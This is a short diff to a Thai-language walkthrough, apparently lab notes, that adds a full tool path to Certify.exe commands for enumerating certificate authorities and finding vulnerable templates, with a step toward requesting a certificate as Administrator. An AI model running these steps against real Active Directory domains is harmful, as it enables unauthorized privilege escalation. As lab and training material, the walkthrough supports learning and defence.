@@ -21,7 +21,7 @@
 
 **ขั้นที่ 0 — Enum**
 ```powershell
-Certify.exe cas
+C:\AD\Tools\Certify.exe cas
 ```
 
 ```powershell
@@ -31,7 +31,7 @@ C:\AD\Tools\Certify.exe cas /domain:moneycorp.local
 **ขั้นที่ 1 — หา Template ที่มีช่องโหว่**
 
 ```powershell
-Certify.exe find /enrolleeSuppliesSubject
+C:\AD\Tools\Certify.exe find /enrolleeSuppliesSubject
 ```
 
 **ขั้นที่ 2 — ขอ Certificate ในชื่อ Administrator**
